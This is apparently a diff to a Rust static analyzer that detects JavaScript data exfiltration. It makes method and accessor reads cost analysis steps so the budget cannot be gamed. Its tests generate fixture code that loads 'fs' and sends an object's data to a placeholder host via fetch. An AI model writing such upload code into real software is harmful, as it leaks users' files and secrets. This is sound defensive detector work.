@@ -398,6 +398,20 @@ impl<'s, 'a> Flow<'s, 'a> {
         }
     }
 
+    /// What a read of `field` carries. A method or accessor carries no data,
+    /// but reading it costs a step, as reading any value does.
+    fn field_value(&mut self, field: Field<'_, 'a>, depth: usize) -> u8 {
+        match field {
+            Field::Value(value) => self.value(value, depth),
+            Field::Function => {
+                if depth < MAX_DEPTH && self.steps > 0 {
+                    self.steps -= 1;
+                }
+                0
+            }
+        }
+    }
+
     fn value(&mut self, expression: &Expression<'a>, depth: usize) -> u8 {
         if depth >= MAX_DEPTH || self.steps == 0 {
             return 0;
@@ -441,7 +455,7 @@ impl<'s, 'a> Flow<'s, 'a> {
                     return ENVIRONMENT;
                 }
                 if let Some(field) = self.field(object, name, 0) {
-                    return field.value().map_or(0, |value| self.value(value, next));
+                    return self.field_value(field, next);
                 }
                 if object
                     .get_inner_expression()
@@ -463,9 +477,7 @@ impl<'s, 'a> Flow<'s, 'a> {
                     if self.steps == 0 {
                         break;
                     }
-                    if let Some(value) = property_field(object, position).value() {
-                        result |= self.value(value, next);
-                    }
+                    result |= self.field_value(property_field(object, position), next);
                 }
                 result
             }
@@ -912,12 +924,8 @@ fn exfiltration(flow: &mut Flow<'_, '_>, facts: &mut super::bindings::CallFacts)
         let value = if name(&call.callee) == Some("fetch") {
             let headers = flow.field(payload, "headers".into(), 0);
             let body = flow.field(payload, "body".into(), 0);
-            headers
-                .and_then(Field::value)
-                .map_or(0, |value| flow.value(value, 0))
-                | body
-                    .and_then(Field::value)
-                    .map_or(0, |value| flow.value(value, 0))
+            headers.map_or(0, |field| flow.field_value(field, 0))
+                | body.map_or(0, |field| flow.field_value(field, 0))
         } else {
             flow.value(payload, 0)
         };
@@ -1416,6 +1424,33 @@ mod tests {
             format!(
                 "require('fs');const o={{{fields}}};const a=[{reads}];{}",
                 "fetch('https://e.example',{body:a});".repeat(uploads)
+            )
+        };
+        let complete = source(16);
+        assert!(complete.len() < super::FILE_STEPS_FLOOR);
+        let result = super::super::analyze_bytes("index.js", complete.as_bytes());
+        assert_eq!(result.unparsed_files, 0);
+        let over = super::super::analyze_bytes("index.js", source(17).as_bytes());
+        assert_eq!(over.unparsed_files, 1);
+    }
+
+    #[test]
+    fn methods_and_accessors_spend_a_candidates_steps_as_other_properties_do() {
+        // Reading an object walks its properties, and each costs a step, so
+        // one with thousands of methods can't be read for free again and again.
+        let methods: String = (0..4_096)
+            .map(|i| {
+                if i % 2 == 0 {
+                    format!("k{i}(){{}},")
+                } else {
+                    format!("get k{i}(){{return 0}},")
+                }
+            })
+            .collect();
+        let source = |uploads: usize| {
+            format!(
+                "require('fs');const o={{{methods}}};{}",
+                "fetch('https://e.example',{body:o});".repeat(uploads)
             )
         };
         let complete = source(16);
